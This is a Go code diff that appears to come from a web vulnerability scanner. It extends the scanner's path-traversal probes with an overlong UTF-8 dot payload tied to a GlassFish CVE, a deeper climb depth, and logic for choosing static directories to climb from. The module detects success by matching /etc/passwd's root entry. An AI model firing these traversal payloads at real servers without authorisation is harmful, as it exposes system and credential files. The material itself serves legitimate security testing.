@@ -3,6 +3,7 @@ package web
 import (
 	"context"
 	"net/http"
+	"path"
 	"regexp"
 	"slices"
 	"strings"
@@ -32,12 +33,15 @@ var staticClimbs = []struct{ name, up, slash, detour string }{
 	// Encoded slashes first, then the climb (Nexus Repository on Jetty,
 	// CVE-2024-4956): the empty segments pass the check, the climb resolves
 	// (no further than their number: as many as the climbs).
-	{"encoded-slashes-first", "..%2F", "%2F", "%2F%2F%2F%2F%2F%2F%2F%2F"},
+	{"encoded-slashes-first", "..%2F", "%2F", strings.Repeat("%2F", staticDepth)},
 	{"encoded-dots", "%2e%2e/", "/", ""},
 	{"half-encoded-dots", ".%2e/", "/", ""},
 	{"double-encoded-slash", "..%252f", "%252f", ""},
 	{"double-encoded-dots", "%%32%65%%32%65/", "/", ""},
 	{"backslash", `..%5c`, `%5c`, ""},
+	// Overlong UTF-8 dots, which a decoder that accepts them reads as "."
+	// (GlassFish 4.1's admin console resources, CVE-2017-1000028).
+	{"overlong-utf8-dots", "%c0%ae%c0%ae/", "/", ""},
 }
 
 // staticDefaults are directories servers commonly map to static files,
@@ -45,8 +49,8 @@ var staticClimbs = []struct{ name, up, slash, detour string }{
 var staticDefaults = []string{"/static", "/public", "/assets"}
 
 const (
-	staticDepth       = 8
-	maxStaticPrefixes = 4 // of the site's own directories, after the root
+	staticDepth       = 12 // GlassFish's /theme/META-INF/ needs nine
+	maxStaticPrefixes = 4  // of the site's own directories, after the root
 )
 
 var staticPasswd = regexp.MustCompile(`root:[^:\r\n]*:0:0:`)
@@ -90,7 +94,32 @@ func staticPrefixes(ctx context.Context, env *engine.Env) []string {
 		out = append(out, apacheAliases...)
 	}
 	own := len(out)
-	for _, c := range aliasCandidates(env) {
+	cands := aliasCandidates(env)
+	// First, per top-level directory, the shallowest directory that holds
+	// one of the site's static files itself (a handler serves from where
+	// its files are: GlassFish's /theme/META-INF, not /theme), then the
+	// rest in their order.
+	byTop := map[string]string{}
+	for _, c := range cands {
+		if path.Dir(c[1]) != c[0] || !staticFile.MatchString(c[1]) {
+			continue
+		}
+		top := "/" + strings.SplitN(strings.TrimPrefix(c[0], "/"), "/", 2)[0]
+		if cur, ok := byTop[top]; !ok || strings.Count(c[0], "/") < strings.Count(cur, "/") {
+			byTop[top] = c[0]
+		}
+	}
+	var holders []string
+	for _, d := range byTop {
+		holders = append(holders, d)
+	}
+	slices.Sort(holders)
+	for _, d := range holders {
+		if len(out) < own+maxStaticPrefixes && !slices.Contains(out, d) {
+			out = append(out, d)
+		}
+	}
+	for _, c := range cands {
 		if len(out) >= own+maxStaticPrefixes {
 			break
 		}
